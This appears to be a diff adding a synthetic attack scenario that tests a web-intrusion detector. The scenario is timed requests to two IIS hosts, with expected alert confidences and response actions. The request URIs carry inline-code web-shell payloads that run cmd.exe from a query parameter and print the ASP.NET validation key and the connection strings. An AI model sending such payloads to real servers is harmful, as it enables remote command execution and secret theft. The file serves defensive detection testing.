@@ -1,0 +1,35 @@
+# Synthetic scenario (review 4, LogScale finding 1 / class "each High rests on its own request's window"). One
+# command request to host A, then 31 min later two secret-bearing requests to host B (a corroborated pair: AIA-03w
+# High on B), then 35 min after those a single command request to host B. No command request has another qualifying
+# request within 30 min of it, so AIA-05 must stay Medium everywhere; the round-3 LogScale form carried the secret
+# pair's flag onto B's later command row after grouping by host and raised AIA-05 High.
+id: atk30_corroboration_flag_carryover
+kind: attack
+title: Command to A, secret pair to B 31 min later, lone command to B 35 min after - AIA-05 stays Medium (no flag carry-over)
+provenance:
+  - 'review 4 LogScale finding (aia_logscale.md WEBSHELL rows); NemesIIS inline-code shapes (as atk14)'
+seed: 3030
+domain: corp.example.org
+assets:
+  - {host: web30a, ip: 192.0.2.40, site: a30.example.org, class: C, role: iis, os: WindowsServer2019}
+  - {host: web30b, ip: 192.0.2.41, site: b30.example.org, class: C, role: iis, os: WindowsServer2019}
+actors:
+  op: 203.0.113.230
+events:
+  - {t: 0, host: web30a, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.QueryString(“cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx', query: 'cmd=whoami', status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 3605}
+  - {t: 1860, host: web30b, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Write(System.Web.Configuration.MachineKeySection.ValidationKey) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 512}
+  - {t: 1890, host: web30b, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Write(System.Configuration.ConfigurationManager.ConnectionStrings(0).ConnectionString) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 498}
+  - {t: 4000, host: web30b, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.QueryString(“cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx', query: 'cmd=hostname', status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 3605}
+expected:
+  aia:
+    - {id: AIA-03w, confidence: High, via: [web]}
+    - {id: AIA-05, confidence: Medium, via: [web], strict: true}
+  forbid_actions: [kill, quarantine, isolate]
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
